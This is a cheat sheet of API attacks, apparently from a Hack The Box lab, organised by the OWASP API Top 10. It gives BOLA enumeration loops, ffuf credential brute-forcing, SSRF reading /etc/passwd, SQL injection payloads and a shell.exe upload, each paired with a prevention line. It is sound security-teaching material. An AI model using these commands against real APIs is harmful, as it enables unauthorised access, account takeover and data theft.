@@ -1,0 +1,145 @@
+==================================================================
+API ATTACKS -- CHEAT SHEET
+OWASP API Security Top 10 (2023)
+==================================================================
+
+# --- Always start here ---
+GET /api/v1/roles/current-user     # check assigned roles before anything else
+# Role naming convention: role name == endpoint it unlocks (e.g. Suppliers_GetAll -> GET /api/v1/suppliers)
+
+##################################################################
+# API1 -- BROKEN OBJECT LEVEL AUTHORIZATION (BOLA / IDOR) -- CWE-639
+##################################################################
+# Endpoint trusts a client-supplied ID instead of the JWT's own identity.
+GET /api/v1/supplier-companies/yearly-reports/1       # swap the integer ID
+GET /api/v1/supplier-companies/yearly-reports/13      # still works -> BOLA
+
+# Mass-abuse with a loop:
+waell@htb[/htb]$ for ((i=1; i<=20; i++)); do
+curl -s -w "\n" -X GET "http://TARGET/api/v1/supplier-companies/yearly-reports/$i" \
+  -H 'accept: application/json' -H "Authorization: Bearer $JWT" | jq
+done
+# Prevention: compare the resource's owning ID against the caller's own ID server-side.
+
+##################################################################
+# API2 -- BROKEN AUTHENTICATION -- CWE-307
+##################################################################
+# Weak password policy leaked via validation error:
+PATCH /api/v1/customers/current-user {"password":"pass"} -> 400 "min 6 chars"
+PATCH /api/v1/customers/current-user {"password":"123456"} -> success: true
+
+# Brute-force email+password together with ffuf (get the failure string first):
+waell@htb[/htb]$ ffuf -w passwords.txt:PASS -w customerEmails.txt:EMAIL \
+  -u http://TARGET/api/v1/authentication/customers/sign-in -X POST \
+  -H "Content-Type: application/json" -d '{"Email":"EMAIL","Password":"PASS"}' \
+  -fr "Invalid Credentials" -t 100
+# Also brute-forceable: OTPs / security-question answers if low-entropy + no rate-limit.
+# Prevention: rate-limit sign-in, enforce strong password policy, add MFA.
+
+##################################################################
+# API3 -- BROKEN OBJECT PROPERTY LEVEL AUTHORIZATION
+##################################################################
+# Excessive Data Exposure (CWE-213): response includes fields caller shouldn't see
+GET /api/v1/suppliers -> leaks email, phoneNumber (not just id/name)
+
+# Mass Assignment (CWE-915): caller can write a field it shouldn't control
+PATCH /api/v1/supplier-companies {"id":"...","isExemptedFromMarketplaceFee":1}
+# Prevention: use whitelisted request/response DTOs, never the raw domain model.
+
+##################################################################
+# API4 -- UNRESTRICTED RESOURCE CONSUMPTION -- CWE-400
+##################################################################
+waell@htb[/htb]$ dd if=/dev/urandom of=cert.pdf bs=1M count=30     # oversized file, no size check
+waell@htb[/htb]$ dd if=/dev/urandom of=shell.exe bs=1M count=10    # wrong extension, no type check
+POST /api/v1/supplier-companies/certificates-of-incorporation      # both accepted
+
+# ASP.NET Core wwwroot/ is public by default -- fetch uploaded files directly:
+waell@htb[/htb]$ curl -O http://TARGET/SupplierCompaniesCertificatesOfIncorporations/shell.exe
+# Prevention: enforce size/extension/content-type limits, AV-scan uploads (ClamAV), authZ on public dirs.
+
+##################################################################
+# API5 -- BROKEN FUNCTION LEVEL AUTHORIZATION (BFLA) -- CWE-200
+##################################################################
+# User has ZERO roles, but a role-gated endpoint responds anyway:
+GET /api/v1/roles/current-user -> "User does not have any roles assigned"
+GET /api/v1/products/discounts (requires ProductDiscounts_GetAll) -> 200 OK anyway
+# Prevention: enforce the role check server-side on every endpoint, no exceptions.
+
+##################################################################
+# API6 -- UNRESTRICTED ACCESS TO SENSITIVE BUSINESS FLOWS
+##################################################################
+# Leaked discount schedule -> buy out stock the second a discount starts, resell later:
+productID: a923b706-...  rate: 70%  start: 2023-03-15  end: 2023-09-15
+# Prevention: gate pricing/discount/inventory-timing data behind strict RBAC.
+
+##################################################################
+# API7 -- SERVER-SIDE REQUEST FORGERY (SSRF) -- CWE-918
+##################################################################
+# PATCH overwrites a stored file-URI field with a local path:
+PATCH /api/v1/supplier-companies {"certificateOfIncorporationPDFFileURI":"/etc/passwd"}
+GET /api/v1/supplier-companies/{ID}/certificates-of-incorporation -> {"base64Data":"..."}
+# decode with: echo '<base64>' | base64 -d   (or CyberChef "From Base64")
+# Prevention: never let user input become a server-side file/URL path; restrict to one whitelisted dir.
+
+##################################################################
+# API8 -- SECURITY MISCONFIGURATION (SQLi) -- CWE-89
+##################################################################
+GET /api/v1/products/laptop/count          -> productsCount: 18
+GET /api/v1/products/laptop'/count         -> errorMessage (SQLi confirmed)
+GET /api/v1/products/laptop' OR 1=1 --/count -> productsCount: 720  (full table)
+# Also check: missing/overly-permissive Access-Control-Allow-Origin (CORS -> CSRF risk)
+# Prevention: parameterized queries / ORM; never concatenate raw input into SQL.
+
+##################################################################
+# API9 -- IMPROPER INVENTORY MANAGEMENT
+##################################################################
+# Old API version left live and UNauthenticated:
+GET /api/v0/customers/deleted -> 200 OK, no JWT required, leaks passwordHash
+# Prevention: remove deprecated versions, or lock them to internal/dev use only.
+
+##################################################################
+# API10 -- UNSAFE CONSUMPTION OF APIS -- CWE-1357
+##################################################################
+# Risk shifts to how YOUR api trusts OTHER apis:
+#   insecure transmission | inadequate validation | weak auth
+#   insufficient rate-limiting | inadequate monitoring
+# Prevention: encrypt transit, validate all third-party data, auth both directions, rate-limit, monitor.
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+A GET takes a plain integer/GUID ID and returns someone else's data
+  -> BOLA: swap the ID, loop it to mass-dump
+
+Login/password-update endpoint accepts weak passwords
+  -> Broken Authentication: brute-force with ffuf (email x password)
+
+A list endpoint returns more fields than the caller's role should see
+  -> Excessive Data Exposure: diff response fields vs. intended scope
+
+A PATCH/POST accepts a field you were never given a UI control for
+  -> Mass Assignment: try sending it anyway (role flags, exemptions, etc.)
+
+A file upload has no visible size/type limit
+  -> Unrestricted Resource Consumption: oversized file + wrong extension
+
+roles/current-user is empty but a "privileged" endpoint still answers
+  -> BFLA: call it anyway
+
+An endpoint leaks pricing/discount/inventory timing with no access control
+  -> Sensitive Business Flow abuse
+
+A field stores a URI/path that a different endpoint later reads back
+  -> SSRF: overwrite it with a local path (/etc/passwd) and re-fetch
+
+A string parameter is concatenated into a query (quote breaks it)
+  -> SQLi: confirm with ', escalate with OR 1=1 --
+
+Swagger/docs show more than one API version
+  -> Improper Inventory Management: check old versions for missing auth
+
+Your API ingests data/behavior from another API
+  -> Unsafe Consumption: audit trust, validation, auth, rate-limits, monitoring
+
+==================================================================
